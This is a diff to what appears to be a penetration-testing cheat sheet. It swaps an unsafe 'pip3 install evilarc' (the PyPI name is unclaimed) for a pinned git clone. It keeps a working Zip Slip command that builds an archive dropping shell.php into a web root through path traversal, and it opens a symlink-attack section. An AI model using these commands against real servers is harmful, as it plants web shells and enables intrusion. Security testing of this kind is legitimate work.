@@ -130,8 +130,9 @@ curl -s -X POST "https://$TARGET/api/generate-pdf" \
 
 ```bash
 # Zip Slip — path traversal via archive filenames
-pip3 install evilarc
-python3 evilarc.py shell.php -o unix -p "../../../var/www/html/" -d 5 -f /tmp/zipslip.zip
+# evilarc is not on PyPI (the name is unclaimed) — clone the author's repo at a pinned commit.
+git clone https://github.com/ptoomey3/evilarc && git -C evilarc checkout f561268a690a96f507798e19af6c570ea3a4cd76
+python3 evilarc/evilarc.py shell.php -o unix -p "../../../var/www/html/" -d 5 -f /tmp/zipslip.zip
 
 # Symlink attack — archive contains symlink to sensitive file
 mkdir -p /tmp/sym_attack
